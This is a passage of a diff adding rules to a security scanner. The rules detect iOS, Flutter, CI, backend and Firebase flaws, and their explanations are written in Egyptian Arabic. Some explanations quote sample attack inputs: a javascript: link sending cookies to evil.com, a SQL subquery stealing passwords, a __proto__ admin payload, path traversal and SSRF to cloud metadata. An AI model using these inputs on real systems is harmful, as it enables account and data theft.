+      why: 'أبل وقفته ومبتقبلش تطبيقات بيه، وفيه ثغرات مش هتتصلح.',
+      fix: 'استبدله بـ WKWebView.',
+      files: R.apple, re: /\bUIWebView\b/ },
+    { id: 'ios-keychain-always', cat: 'ios', sev: 'medium',
+      title: 'Keychain بيتقري والموبايل مقفول',
+      why: 'kSecAttrAccessibleAlways بيخلي البيانات متاحة حتى قبل ما اليوزر يفتح الموبايل.',
+      fix: 'استخدم kSecAttrAccessibleAfterFirstUnlock أو WhenUnlocked.',
+      files: R.apple, re: /kSecAttrAccessibleAlways(ThisDeviceOnly)?\b/,
+      fix_: { safe: true, to: (m, line) => line.replace(/kSecAttrAccessibleAlways(ThisDeviceOnly)?\b/, (s, t) => 'kSecAttrAccessibleAfterFirstUnlock' + (t || '')) } },
+    { id: 'ios-trust-all', cat: 'ios', sev: 'critical',
+      title: 'التحقق من شهادة SSL مقفول في iOS',
+      why: 'أي حد على الشبكة يقدر يعمل نفسه السيرفر ويقرا كل البيانات.',
+      fix: 'شيل DisabledTrustEvaluator / قبول أي شهادة، واستخدم التحقق الافتراضي أو Pinning.',
+      files: R.apple, re: /DisabledTrustEvaluator|DisabledEvaluator|\.disableEvaluation|allowInvalidCertificates\s*=\s*(true|YES)|validatesDomainName\s*=\s*(false|NO)/ },
+    { id: 'ios-log-secret', cat: 'ios', sev: 'low',
+      title: 'طباعة بيانات حساسة في الـ Console',
+      why: 'الـ Logs بتتقري من الجهاز ومن تقارير الأعطال.',
+      fix: 'امسح السطر أو حطه جوه #if DEBUG.',
+      files: R.apple, re: /\b(print|NSLog|os_log|debugPrint)\s*\([^)]*(password|passwd|token|secret|otp)/i },
+
+    /* ===== Flutter ===== */
+    { id: 'dart-bad-cert', cat: 'flutter', sev: 'critical',
+      title: 'Flutter: badCertificateCallback بيقبل أي شهادة',
+      why: 'كل اتصالات التطبيق بقت مكشوفة لأي حد على نفس الشبكة.',
+      fix: 'امسح الـ callback، ولو السيرفر بشهادة خاصة استخدم SecurityContext بالشهادة دي بس.',
+      files: R.dart, re: /badCertificateCallback\s*=\s*\(?[^)]*\)?\s*(=>\s*true|\{\s*return\s+true\s*;?\s*\})/,
+      fix_: { safe: true, note: 'الدالة بقت ترجع false = ترفض الشهادات المزورة.', to: (m, line) => line.replace(/=>\s*true/, '=> false').replace(/return\s+true/, 'return false') } },
+    { id: 'dart-prefs-secret', cat: 'flutter', sev: 'medium',
+      title: 'Flutter: توكن أو باسورد في SharedPreferences',
+      why: 'SharedPreferences بيتخزن كنص عادي على أندرويد و iOS.',
+      fix: 'استخدم flutter_secure_storage (مجانية): await storage.write(key: "token", value: token);',
+      files: R.dart, re: /\.setString\s*\(\s*["'][^"']*(token|password|passwd|secret|pin|otp)/i },
+    { id: 'dart-print-secret', cat: 'flutter', sev: 'low',
+      title: 'Flutter: طباعة بيانات حساسة',
+      why: 'print بيطلع في Logcat حتى في نسخة الـ release.',
+      fix: 'استخدم debugPrint جوه if (kDebugMode) أو امسح السطر.',
+      files: R.dart, re: /\b(print|debugPrint|log)\s*\([^)]*(password|passwd|token|secret|otp)/i },
+    { id: 'dart-webview-js', cat: 'flutter', sev: 'low',
+      title: 'WebView في Flutter بجافاسكريبت مفتوح على روابط خارجية',
+      why: 'لو بتفتح روابط مش بتاعتك، الصفحة تقدر تتواصل مع التطبيق عن طريق الـ JavaScriptChannel.',
+      fix: 'اعمل NavigationDelegate يمنع أي دومين غير دومينك.',
+      files: R.dart, re: /JavaScriptMode\.unrestricted|javascriptMode:\s*JavascriptMode\.unrestricted/,
+      when: (m, line, ctx) => /JavaScriptChannel|addJavaScriptChannel|javascriptChannels/.test(ctx.text) && !/NavigationDelegate|navigationDelegate/.test(ctx.text) },
+
+    /* ===== GitHub Actions ===== */
+    { id: 'gha-injection', cat: 'ci', sev: 'high',
+      title: 'GitHub Actions: نص من issue أو PR جوه أمر run',
+      why: 'أي حد يفتح issue بعنوان فيه أوامر يشغّلها على الـ runner ويسرق الـ secrets.',
+      fix: 'حط القيمة في env: الأول واستخدمها كـ "$TITLE" جوه الأمر.',
+      files: R.wf, re: /\$\{\{\s*github\.event\.(issue|pull_request|comment|review|review_comment|head_commit|discussion)\.[\w.]*(title|body|message|name|ref|label)\s*\}\}/,
+      when: (m, line) => !/^\s*(env|with|if)\b|^\s*[\w-]+:\s*\$\{\{/.test(line) },
+    { id: 'gha-prt', cat: 'ci', sev: 'high',
+      title: 'GitHub Actions: pull_request_target بيعمل checkout لكود الـ PR',
+      why: 'كود أي حد بيبعت PR بيتنفذ ومعاه صلاحيات الكتابة والـ secrets بتوعك.',
+      fix: 'استخدم pull_request بدلها، أو متعملش checkout لـ head الـ PR.',
+      files: R.wf, mre: /pull_request_target[\s\S]*?ref:\s*\$\{\{\s*github\.event\.pull_request\.head\.(sha|ref)/g },
+
+    /* ===== طبقة الثغرات المستخبية ===== */
+    { id: 'secret-fallback', cat: 'secrets', sev: 'high',
+      title: 'سر ليه قيمة احتياطية مكتوبة في الكود',
+      why: 'لو متغير البيئة اتنسي على السيرفر، التطبيق بيشتغل بالقيمة المكتوبة — وأي حد شاف الكود يعرفها ويزوّر توكنات دخول.',
+      fix: 'لو المتغير مش موجود وقّف التشغيل: if (!process.env.JWT_SECRET) throw new Error("JWT_SECRET missing")',
+      files: R.code,
+      re: /(process\.env\.|process\.env\[["']|os\.environ\.get\(\s*["']|os\.getenv\(\s*["']|getenv\(\s*["']|Platform\.environment\[["'])(\w*(SECRET|KEY|TOKEN|PASS|PRIVATE|SALT)\w*)["']?\]?\s*(\|\||\?\?|,|\bor\b)\s*["'`]([^"'`\s]{4,})["'`]/i },
+    { id: 'sql-injection-ml', cat: 'backend', sev: 'high',
+      title: 'استعلام SQL متقسم على كذا سطر وفيه متغير جوه ${}',
+      why: 'حتى لو باقي الاستعلام بيستخدم ?، أي ${} جوه نص الـ SQL (خصوصًا ORDER BY أو اسم عمود) بيدخل زي ما هو — المهاجم يبعت sort=(SELECT password FROM users LIMIT 1) ويطلع الداتا.',
+      fix: 'القيم تبقى ? دايمًا. وأسماء الأعمدة والاتجاه (ORDER BY) اختارهم من قايمة مسموحة: const col = ["price","created_at"].includes(sort) ? sort : "created_at";',
+      files: /\.(m?js|cjs|ts|dart|kt)$/i,
+      mre: /`[^`]*\b(?:SELECT\s[^`]*?\sFROM|INSERT\s+INTO|UPDATE\s+\w+\s+SET|DELETE\s+FROM)\b[^`]*\$\{[^}]+\}[^`]*`/gi,
+      when: m => m[0].includes('\n') && !/^\$\{\s*(placeholders|cols|columns|fields|table|tableName)\s*\}$/.test((m[0].match(/\$\{[^}]+\}/g) || []).join('')) },
+    { id: 'nosql-where', cat: 'backend', sev: 'critical',
+      title: 'MongoDB $where فيه متغيرات (JavaScript Injection)',
+      why: '$where بيشغّل جافاسكريبت جوه قاعدة البيانات — أي مدخل يوصله يقدر يرجّع كل الداتا أو يوقّف السيرفر بلوب لا نهائي.',
+      fix: 'استبدل $where بفلاتر عادية: { userId: id, stocks: { $gt: threshold } }',
+      files: /\.(m?js|cjs|ts)$/i, re: /\$where["']?\s*:\s*(`[^`]*\$\{|["'][^"']*["']\s*\+|\w)/ },
+    { id: 'hardcoded-crypto-key', cat: 'secrets', sev: 'high',
+      title: 'مفتاح تشفير أو IV ثابت مكتوب في الكود',
+      why: 'أي حد يفك التطبيق (apktool أو قراءة الـ JS) ياخد المفتاح ويفك كل البيانات المتشفرة — التشفير بقى شكلي.',
+      fix: 'ولّد المفتاح وخزّنه في Android Keystore / iOS Keychain، أو خلّي التشفير على السيرفر. والـ IV يتولّد عشوائي مع كل عملية.',
+      files: /\.(java|kt|dart|swift|m?js|cjs|ts|cs)$/i,
+      re: /\b(?:String|val|var|const|let|final|static\s+final\s+String|private\s+(?:static\s+)?(?:final\s+)?String)\s+(\w*(?:key|secret|iv|salt|passphrase|cipher)\w*)\s*(?::\s*\w+\s*)?=\s*["'`]([^"'`]{8,})["'`]|\bbyte\[\]\s+(\w*(?:iv|key)\w*)\s*=\s*\{/i,
+      when: (m, line, ctx) => /Cipher|createCipheriv|CryptoJS|SecretKeySpec|encrypt|AES|IvParameterSpec|Encrypter/i.test(ctx.text) && !PLACEHOLDER.test(m[2] || 'x') && !/(name|alias|label|prefs?|storage|header|field)\b/i.test(m[1] || '') },
+    { id: 'jwt-decode', cat: 'backend', sev: 'critical',
+      title: 'jwt.decode بيتستخدم مكان jwt.verify للدخول',
+      why: 'decode بيقرا التوكن من غير ما يتأكد من التوقيع — أي حد يكتب توكن بإيده فيه role: "admin" ويدخل لوحة التحكم.',
+      fix: 'استخدم jwt.verify(token, secret, { algorithms: ["HS256"] }) جوه try/catch وارجع 401 لو فشل.',
+      files: /\.(m?js|cjs|ts)$/i, re: /\bjwt\.decode\s*\(/,
+      when: (m, line, ctx) => /req\.user\s*=|\bnext\s*\(\s*\)|status\(\s*401/.test(ctx.text) ? 'critical' : 'low' },
+    { id: 'backdoor', cat: 'backend', sev: 'critical',
+      title: 'باب خلفي: صلاحية أدمن من باراميتر في الطلب',
+      why: 'أي حد يضيف الباراميتر ده للرابط يبقى أدمن. شرط NODE_ENV مش حماية — لو اتنسي على السيرفر الباب مفتوح للعالم.',
+      fix: 'امسح الكود ده خالص. لو محتاجه في التجربة استخدم حساب أدمن تجريبي بدل باراميتر.',
+      files: /\.(m?js|cjs|ts|py|php\d?)$/i,
+      mre: /if\s*\(?[^\n{]*(req\.(query|body|headers|params|cookies)|request\.(args|GET|headers)|\$_(GET|REQUEST|COOKIE))[^\n{]*\)?\s*[{:]?[^}]{0,160}?\b(role|is_?admin|isAdmin|admin)\b["']?\s*[:=]\s*(["']admin["']|(?:true|True|1)\b)/g },
+    { id: 'loose-compare', cat: 'backend', sev: 'high',
+      title: 'مقارنة مفتاح سري بـ == أو من غير timingSafeEqual',
+      why: 'لو المفتاح مش متظبط على السيرفر والهيدر مش مبعوت، undefined == undefined بترجع true والكل يدخل. والمقارنة العادية كمان بتسرّب المفتاح حرف حرف بالتوقيت.',
+      fix: 'اتأكد إن المفتاح موجود الأول، وقارن بـ crypto.timingSafeEqual(Buffer.from(a), Buffer.from(b)).',
+      files: /\.(m?js|cjs|ts)$/i,
+      re: /(req\.(get|header)\(\s*["'][^"']*(key|token|secret|signature|auth)[^"']*["']\s*\)|req\.(headers|query|body)(\.[\w]*(key|token|secret|signature)\w*|\[["'][\w-]*(key|token|secret|signature)[\w-]*["']\]))\s*(!=|==)=?\s*[\w$.[\]"']+|[\w$.]*(key|token|secret|signature)\w*\s*(!=|==)=?\s*req\.(get|header|headers|query|body)/i,
+      when: m => /[^=!]==[^=]|!=[^=]/.test(m[0]) ? 'high' : 'medium',
+      fix_: { safe: false, note: 'غيّرت == لـ === — ولسه لازم تتأكد إن المفتاح متظبط على السيرفر.', to: (m, line) => /[^=!]==[^=]/.test(m[0]) ? line.replace(m[0], m[0].replace(/([^=!])==([^=])/, '$1===$2')) : null } },
+    { id: 'predictable-token', cat: 'backend', sev: 'high',
+      title: 'توكن أو كود سري متكوّن من الوقت أو الـ ID',
+      why: 'Date.now() والـ ID أرقام ممكن تتخمن — المهاجم يحسب توكن استرجاع الباسورد ويغيّر باسورد أي حد.',
+      fix: 'crypto.randomBytes(32).toString("hex") في Node، أو secrets.token_urlsafe() في Python.',
+      files: R.code, re: /\b(\w*(token|reset|otp|code|secret|nonce|salt|invite|verif)\w*)\s*[:=]\s*[^;\n]*(Date\.now\(\)|new Date\(\)\.getTime\(\)|time\.time\(\)|uniqid\(|millisecondsSinceEpoch|System\.currentTimeMillis\(\))/i,
+      when: (m, line) => !/exp|time|date|ttl|age|At$|created|updated|until|stamp|duration|delay/i.test(m[1]) && !/randomBytes|randomUUID|getRandomValues|secrets\.|Random\.secure|SecureRandom/.test(line) },
+    { id: 'redos', cat: 'backend', sev: 'medium',
+      title: 'Regex ممكن يوقّع السيرفر (ReDoS)',
+      why: 'الـ regex فيه تكرار جوه تكرار — نص طويل مقصود يخلّي المعالج يلف ثواني أو دقايق، والسيرفر كله يقف.',
+      fix: 'شيل التكرار المتداخل (زي (x+)+)، أو استخدم مكتبة validator للإيميل، وحط حد لطول النص قبل الـ regex.',
+      files: /\.(m?js|cjs|jsx|ts|tsx|py|php\d?|java|kt|dart|rb)$/i,
+      re: /(?:^|[=(,:!&|?{;]|return)\s*\/(?![*/\s])((?:\\.|\[(?:\\.|[^\]\\])*\]|[^/\\\n])+)\/[gimsuy]*|(?:RegExp|compile|Pattern\.compile|preg_match(?:_all)?)\s*\(\s*r?["'`]([^"'`]+)["'`]/,
+      when: m => /\((?:[^()\\]|\\.)*?(?:[+*]|\{\d+,\d*\})(?:[^()\\]|\\.)*?\)(?:[+*]|\{\d+,\d*\})|\((?:[^()\\]|\\.)*\((?:[^()\\]|\\.)*\)(?:[+*]|\{\d+,\d*\})(?:[^()\\]|\\.)*\)(?:[+*]|\{\d+,\d*\})/.test(m[1] || m[2] || '') },
+    { id: 'proto-pollution', cat: 'backend', sev: 'high',
+      title: 'دمج كائنات من غير حماية من __proto__ (Prototype Pollution)',
+      why: 'لو اتبعت للدالة JSON فيه "__proto__": {"isAdmin": true}، كل الكائنات في السيرفر هتورث الخاصية دي — تخطي صلاحيات أو وقوع السيرفر.',
+      fix: 'تجاهل المفاتيح الخطيرة في اللوب: if (key === "__proto__" || key === "constructor" || key === "prototype") continue;',
+      files: /\.(m?js|cjs|ts)$/i,
+      mre: /for\s*\(\s*(?:const|let|var)\s+(\w+)\s+in\s+(\w+)\s*\)\s*\{[\s\S]{0,400}?\w+\[\1\]\s*=/g,
+      when: (m, line, ctx) => {
+        const body = ctx.text.slice(ctx.offset, ctx.offset + 500);
+        if (/__proto__|hasOwnProperty|Object\.hasOwn/.test(body)) return false;
+        const fn = ctx.text.slice(0, ctx.offset).match(/function\s+(\w+)\s*\([^)]*\)\s*\{[^]*$/);
+        return fn && new RegExp('\\b' + fn[1] + '\\s*\\(').test(body) ? 'high' : 'medium';
+      },
+      fix_: { safe: true, note: 'ضفت سطر بيتجاهل __proto__ و constructor و prototype.',
+        mto: m => m[0].replace(/\{(\r?\n)([ \t]*)/, (s, nl, ind) => `{${nl}${ind}if (${m[1]} === '__proto__' || ${m[1]} === 'constructor' || ${m[1]} === 'prototype') continue;${nl}${ind}`) } },
+    { id: 'mass-assignment', cat: 'backend', sev: 'high',
+      title: 'حفظ req.body كله في الداتابيز (Mass Assignment)',
+      why: 'اليوزر يقدر يبعت حقول إنت مش متوقعها زي role: "admin" أو balance أو verified وتتحفظ عادي.',
+      fix: 'اختار الحقول المسموحة بس: const { name, phone } = req.body; واحفظهم هما بس.',
+      files: /\.(m?js|cjs|ts)$/i,
+      re: /\.(create|insert\w*|update\w*|findByIdAndUpdate|findOneAndUpdate|set|save|upsert|build)\s*\([^;]*(?<![\w.])req\.body\s*[,)]|Object\.assign\s*\([^,]+,\s*req\.body\s*\)|\{\s*\.\.\.req\.body\s*[,}]/ },
+    { id: 'path-traversal-2', cat: 'backend', sev: 'high',
+      title: 'مسار ملف متكوّن من مدخلات اليوزر (Path Traversal)',
+      why: 'path.join مبيمنعش ../ — المهاجم يطلب ../../.env أو ../config.js ويقرا أسرار السيرفر.',
+      fix: 'استخدم path.basename(name)، أو اتأكد إن path.resolve(file).startsWith(path.resolve(UPLOAD_DIR) + path.sep).',
+      files: /\.(m?js|cjs|ts|py)$/i,
+      mre: /(\w+)\s*=\s*(?:path\.(?:join|resolve)|os\.path\.join)\s*\([^)]*(?:req\.(?:params|query|body)|request\.(?:args|form))[^)]*\)[\s\S]{0,400}?(?:sendFile|readFile\w*|createReadStream|download|unlink\w*|send_file|open)\s*\(\s*\1\b/g,
+      fix_: { safe: true, note: 'اسم الملف بقى بيعدي على path.basename فمبقاش يقدر يطلع برّه الفولدر.',
+        mto: m => m[0].replace(/(req\.(?:params|query|body)(?:\.\w+|\[["']\w+["']\]))/, 'path.basename(String($1))') } },
+    { id: 'ssrf', cat: 'backend', sev: 'high',
+      title: 'السيرفر بيفتح أي رابط اليوزر يبعته (SSRF)',
+      why: 'المهاجم يخلّي سيرفرك يطلب روابط داخلية زي http://169.254.169.254 (مفاتيح السحابة) أو localhost ويقرا الرد.',
+      fix: 'اسمح بدومينات معيّنة بس، وارفض أي IP داخلي (10.x, 127.x, 169.254.x, 192.168.x) بعد ما تحل الدومين.',
+      files: /\.(m?js|cjs|ts|py|php\d?)$/i,
+      mre: /\b(?:fetch|axios(?:\.(?:get|post|request))?|(?:got|needle|superagent|request)(?:\.(?:get|post))?|https?\.get|requests\.(?:get|post)|urlopen|file_get_contents|curl_init)\s*\(\s*(?:req\.(?:query|body|params)|request\.(?:args|form|GET|POST)|\$_(?:GET|POST|REQUEST))|(?:const|let|var)\s+(\w+)\s*=\s*(?:req\.(?:query|body|params)|request\.(?:args|form))[^\n]*[\s\S]{0,300}?\b(?:fetch|axios(?:\.(?:get|post))?|(?:got|needle|superagent|request)(?:\.(?:get|post))?|https?\.get|requests\.(?:get|post)|urlopen)\s*\(\s*\1\b/g },
+    { id: 'xxe', cat: 'backend', sev: 'high',
+      title: 'قراءة XML بكيانات خارجية مفعّلة (XXE)',
+      why: 'ملف XML مصمم يقدر يقرا ملفات السيرفر (/etc/passwd و .env) أو يخلّي السيرفر يطلب روابط داخلية.',
+      fix: 'اقفل الكيانات الخارجية: noent: false، و resolve_entities=False في lxml.',
+      files: R.code, re: /noent\s*:\s*true|resolve_entities\s*=\s*True|XML_PARSE_NOENT|LIBXML_NOENT|setExpandEntityReferences\s*\(\s*true/,
+      fix_: { safe: true, to: (m, line) => line.replace(/noent\s*:\s*true/, 'noent: false').replace(/resolve_entities\s*=\s*True/, 'resolve_entities=False').replace(/setExpandEntityReferences\s*\(\s*true/, 'setExpandEntityReferences(false') } },
+    { id: 'shell-true', cat: 'backend', sev: 'high',
+      title: 'execFile / spawn شغال بـ shell: true',
+      why: 'shell: true بيلغي حماية execFile — لو أي argument جاي من اليوزر، كتابة ; أو $( ) جواه تشغّل أوامر على السيرفر.',
+      fix: 'شيل shell: true — execFile بيشتغل من غيرها وبيعامل كل argument كنص عادي.',
+      files: /\.(m?js|cjs|ts)$/i, re: /\b(execFile|execFileSync|spawn|spawnSync)\s*\([^;]*shell\s*:\s*true/,
+      when: (m, line) => /req\.|body|query|params|input/i.test(line) ? 'critical' : 'medium',
+      fix_: { safe: false, note: 'شيلت shell: true — لو الأمر محتاج pipes أو wildcards راجعه.',
+        to: (m, line) => line.replace(/\{\s*shell\s*:\s*true\s*\}/, '{}').replace(/,\s*shell\s*:\s*true/, '').replace(/shell\s*:\s*true\s*,\s*/, '') } },
+    { id: 'cors-reflect', cat: 'backend', sev: 'high',
+      title: 'CORS بيرجّع أي Origin يطلب',
+      why: 'السيرفر بيقول لأي موقع "اتفضل" — ومع الكوكيز موقع خبيث يقرا بيانات اليوزر المسجّل من غير ما يحس.',
+      fix: 'قارن الـ Origin بقايمة دومينات مسموحة قبل ما ترجّعه: if (ALLOWED.includes(origin)) res.header(...)',
+      files: /\.(m?js|cjs|ts|py|php\d?)$/i,
+      re: /Access-Control-Allow-Origin["']?\s*[,:=]\s*(req\.(headers\.origin|headers\[["']origin["']\]|get\(\s*["']origin["']\s*\)|header\(\s*["']origin["']\s*\))|request\.headers\.get\(\s*["']Origin["']|\$_SERVER\[["']HTTP_ORIGIN["']\])/i },
+    { id: 'race-check', cat: 'backend', sev: 'medium',
+      title: 'فحص ثم تعديل من غير Transaction (Race Condition)',
+      why: 'لو اتبعت 20 طلب في نفس اللحظة، كلهم هيعدّوا الفحص قبل ما أول واحد يعدّل — كوبون يتصرف 20 مرة أو رصيد يتسحب مرتين.',
+      fix: 'خلّي الفحص والتعديل في خطوة واحدة: UPDATE coupons SET used = 1 WHERE id = ? AND used = 0 واتأكد إن affectedRows = 1، أو استخدم Transaction مع SELECT ... FOR UPDATE.',
+      files: /\.(m?js|cjs|ts|py|php\d?|dart)$/i,
+      mre: /SELECT[^`'"]*FROM\s+(\w+)[\s\S]{0,400}?\.(used|redeemed|claimed|is_used|isUsed|status|balance|stock)\b[\s\S]{0,400}?UPDATE\s+\1\s+SET\s+\2/gi,
+      when: (m, line, ctx) => !/transaction|beginTransaction|FOR UPDATE|runTransaction|LOCK/i.test(ctx.text) },
+    { id: 'idor', cat: 'backend', sev: 'medium',
+      title: 'بيرجّع بيانات بالـ ID من غير ما يتأكد إنها بتاعة اليوزر (IDOR)',
+      why: 'أي يوزر مسجّل يغيّر الرقم في الرابط (/orders/1001 ← /orders/1002) ويشوف طلبات وعناوين وأرقام الناس التانية.',
+      fix: 'ضيف صاحب الداتا للبحث: Orders.findOne({ _id: req.params.id, userId: req.user.id })',
+      files: /\.(m?js|cjs|ts)$/i,
+      mre: /\.(?:get|delete|put|patch)\s*\(\s*(["'`])([^"'`]*:(\w+)[^"'`]*)\1\s*,[^{]*\{([\s\S]{0,400}?)\}\s*\)\s*;/g,
+      when: m => {
+        const [, , route, param, body] = m;
+        if (!new RegExp('(findById|findByPk|findOne|doc|getById|get)\\s*\\(\\s*req\\.params\\.' + param + '\\s*\\)|WHERE\\s+id\\s*=\\s*\\?[^;]*req\\.params\\.' + param).test(body)) return false;
+        if (!/order|user|invoice|message|payment|address|profile|account|chat|booking|cart|wallet|file|document|ticket|customer/i.test(route + body)) return false;
+        return !/req\.user|userId|ownerId|owner|uid|role|isAdmin|requireAdmin/.test(body);
+      } },
+    { id: 'js-url', cat: 'web', sev: 'medium',
+      title: 'رابط من البيانات بيتحط في href من غير فحص',
+      why: 'لو اليوزر كتب موقعه javascript:fetch("//evil.com?c="+document.cookie) وأي حد داس عليه، الكود يتنفذ في موقعك (XSS).',
+      fix: 'اقبل الرابط بس لو بيبدأ بـ http:// أو https://: if (/^https?:\\/\\//i.test(url)) link.href = url;',
+      files: R.web, re: /\.(href|src|action|formAction)\s*=\s*(?!\s*["'`])([\w$.[\]]+)\s*;?\s*$/,
+      when: (m, line) => !/location/.test(line) && /user|seller|profile|website|url|link|data|item|res|json|param|comment|review|post|author/i.test(m[2]),
+      fix_: { safe: true, note: 'الرابط بيتحط بس لو بيبدأ بـ http أو https.',
+        to: (m, line) => line.replace(/^(\s*)(.*?)\s*=\s*([\w$.[\]]+)\s*;?\s*$/, (s, ind, lhs, rhs) => `${ind}if (/^https?:\\/\\//i.test(String(${rhs}))) ${lhs} = ${rhs};`) } },
+    { id: 'origin-bypass', cat: 'web', sev: 'high',
+      title: 'فحص origin بـ indexOf / includes ممكن يتخدع',
+      why: '"https://souq.app.evil.com" و "https://evilsouq.app" فيهم اسم الدومين بتاعك — والفحص هيعدّيهم كأنهم انت.',
+      fix: 'قارن بالمساواة الكاملة: if (event.origin !== "https://your-domain.com") return;',
+      files: R.web, re: /\.origin\s*\.\s*(indexOf|includes|match|search|startsWith|endsWith)\s*\(/ },
+    { id: 'client-redirect', cat: 'web', sev: 'medium',
+      title: 'تحويل لرابط من الـ URL من غير فحص (Open Redirect)',
+      why: 'لينك زي yoursite.com/login?next=https://fake-site.com بيودّي اليوزر لموقع مزيف بعد ما يسجل دخول — تصيد مقنع جدًا.',
+      fix: 'اسمح بالمسارات الداخلية بس: if (next.startsWith("/") && !next.startsWith("//")) location.href = next;',
+      files: R.web,
+      mre: /(?:const|let|var)\s+(\w+)\s*=\s*[^;\n]*\.get\(\s*["'](?:next|redirect\w*|return\w*|url|to|goto|continue|dest\w*)["']\s*\)[^;\n]*;?[\s\S]{0,400}?(?:location(?:\.href)?\s*=|location\.(?:assign|replace)\()\s*\1\b|(?:location(?:\.href)?\s*=|location\.(?:assign|replace)\()\s*[^;\n]*\.get\(\s*["'](?:next|redirect\w*|return\w*|url|to|goto|continue|dest\w*)["']/g,
+      fix_: { safe: true, note: 'التحويل بقى للمسارات الداخلية بس (/...) — أي رابط برّه بيرجع للرئيسية.',
+        mto: m => m[1] ? m[0].replace(new RegExp('(location(?:\\.href)?\\s*=\\s*)' + m[1] + '\\b'), `$1(/^\\/(?!\\/)/.test(${m[1]}) ? ${m[1]} : '/')`) : m[0] } },
+    { id: 'fs-field-escalation', cat: 'firebase', sev: 'high',
+      title: 'اليوزر يقدر يكتب أي حقل في الدوكيومنت بتاعه (حتى role)',
+      why: 'الشرط بيتأكد إن الدوكيومنت بتاعه بس — لكن مبيمنعوش يكتب role: "admin" أو balance. وقواعدك نفسها بتعتمد على role!',
+      fix: 'امنع الحقول الحساسة: allow update: if request.auth.uid == uid && !request.resource.data.diff(resource.data).affectedKeys().hasAny(["role", "isAdmin"]);',
+      files: R.rules, re: /allow\s+(?=[^:;]*\b(update|write|create)\b)([\w\s,]+):\s*if\s+request\.auth\.uid\s*==\s*(\w+)\s*;/,
+      when: (m, line, ctx) => {
+        const before = ctx.text.slice(Math.max(0, ctx.offset - 300), ctx.offset);
+        return /match\s+\/(users|profiles|accounts|members|customers)\/\{\w+\}[^}]*$/.test(before) || /\.role\b|isAdmin/.test(ctx.text) ? 'high' : 'medium';
+      },
+      fix_: { safe: false, note: 'منعت تعديل role و isAdmin و admin — لو عندك حقول حساسة تانية (balance مثلًا) ضيفها للقايمة.',
+        to: (m, line) => /\bwrite\b/.test(m[2]) ? null : line.replace(/;\s*$/, /\bupdate\b/.test(m[2])
+          ? " && !request.resource.data.diff(resource.data).affectedKeys().hasAny(['role', 'isAdmin', 'admin']);"
+          : " && !request.resource.data.keys().hasAny(['role', 'isAdmin', 'admin']);") } },
+    { id: 'fs-auth-read', cat: 'firebase', sev: 'high',
+      title: 'أي يوزر مسجّل يقرا داتا كل الناس',
+      why: 'request.auth != null معناها "أي حد عامل حساب" — يعني أي حد يسجّل في تطبيقك يقرا طلبات وعناوين وأرقام كل العملاء.',
+      fix: 'اربط القراءة بصاحب الداتا: allow read: if request.auth.uid == resource.data.uid;',
+      files: R.rules, re: /allow\s+(read|get|list)(\s*,\s*\w+)*\s*:\s*if\s+request\.auth\s*!=\s*null\s*;/,
+      when: (m, line, ctx) => {
+        const mm = ctx.text.slice(Math.max(0, ctx.offset - 300), ctx.offset).match(/match\s+\/(\w+)\/\{\w+\}[^}]*$/);
+        return !!mm && /order|user|profile|payment|invoice|message|chat|customer|address|booking|reservation|wallet|cart/i.test(mm[1]);
+      },
+      fix_: { safe: false, note: 'القراءة بقت لصاحب الدوكيومنت بس (حقل uid) — لو اسم الحقل عندك مختلف (userId مثلًا) غيّره، والأدمن محتاج شرط لوحده.',
+        to: (m, line) => line.replace(/request\.auth\s*!=\s*null/, 'request.auth != null && request.auth.uid == resource.data.uid') } },
+    { id: 'storage-unbounded', cat: 'firebase', sev: 'medium',
+      title: 'رفع ملفات على Storage من غير حد للحجم أو النوع',
+      why: 'أي يوزر يرفع ملفات بالجيجات أو HTML/SVG فيه سكريبت على الدومين بتاعك — والفاتورة عليك.',
+      fix: 'request.resource.size < 5 * 1024 * 1024 && request.resource.contentType.matches("image/.*")',
+      files: /(^|\/)storage\.rules$/i, re: /allow\s+(?=[^:;]*\b(write|create)\b)[\w\s,]+:\s*if\s+([^;]*);/,
+      when: m => !/request\.resource\.(size|contentType)/.test(m[2]) && !/^\s*false\s*$/.test(m[2]),
+      fix_: { safe: false, note: 'حد 5 ميجا وصور بس — عدّل الرقم أو النوع حسب اللي بترفعه.',
+        to: (m, line) => line.replace(/:\s*if\s+([^;]*);/, (s, c) => ': if ' + c.trim() + " && request.resource.size < 5 * 1024 * 1024 && request.resource.contentType.matches('image/.*');") } },
+    { id: 'dart-cert-cond', cat: 'flutter', sev: 'high',
+      title: 'Flutter: قبول شهادات SSL بشرط ضعيف',
+      why: 'أي شرط غير false معناه إن فيه شهادات مزورة هتتقبل: kDebugMode بيفتح الباب، و issuer.contains أي حد يكتبه في شهادة مزورة.',
+      fix: 'امسح badCertificateCallback. لو عايز Pinning قارن بصمة SHA-256 للشهادة (cert.der) ببصمة ثابتة.',
+      files: R.dart, mre: /badCertificateCallback\s*=\s*\([^)]*\)\s*(?:=>\s*([^;]+);|\{([\s\S]{0,300}?)\})/g,
+      when: m => {
+        const b = (m[1] || m[2] || '').trim();
+        if (/^(false|return\s+false\s*;?)$/.test(b) || /^(true|return\s+true\s*;?)$/.test(b)) return false;
+        return /sha256|sha1|fingerprint|\.der\b/.test(b) ? 'low' : 'high';
+      },
+      fix_: { safe: true, note: 'الـ callback بقى يرفض أي شهادة مش سليمة.', mto: m => m[1] ? m[0].replace(/=>\s*([^;]+);$/, '=> false;') : null } },
+    { id: 'webview-deeplink', cat: 'android', sev: 'high',
+      title: 'WebView بيفتح رابط جاي من Intent / Deep link',
+      why: 'أي تطبيق أو لينك (souq://pay?checkout=https://evil.com) يفتح صفحة خبيثة جوه تطبيقك بجافاسكريبت شغال.',
+      fix: 'اتأكد إن الرابط على دومينك بالظبط قبل loadUrl: if (Uri.parse(url).host == "pay.your-domain.com") web.loadUrl(url)',
+      files: R.jvm,
+      mre: /(?:val|var|String|final\s+String)\s+(\w+)\s*=\s*[^;\n]*(?:intent|getIntent\(\))[^;\n]*(?:getQueryParameter|getStringExtra|\.data|getData\(\)|extras)[^\n]*[\s\S]{0,400}?\.loadUrl\s*\(\s*\1\b|\.loadUrl\s*\(\s*[^)]*(?:intent|getIntent\(\))[^)]*(?:getQueryParameter|getStringExtra|data)/g },
+  ];
+
+  // ملفات خطر وجودها في الريبو أصلًا (من غير ما نقراها)
+  const FILE_RULES = [
+    { id: 'env-file', cat: 'secrets', sev: 'high',
+      title: 'ملف .env مرفوع في الريبو',
+      why: 'ملفات .env فيها عادةً كل أسرار المشروع (باسوردات، مفاتيح API) وكده بقت مكشوفة.',
+      fix: 'امسح الملف من الريبو وضيف .env لـ .gitignore، وغيّر كل الأسرار اللي كانت فيه.',
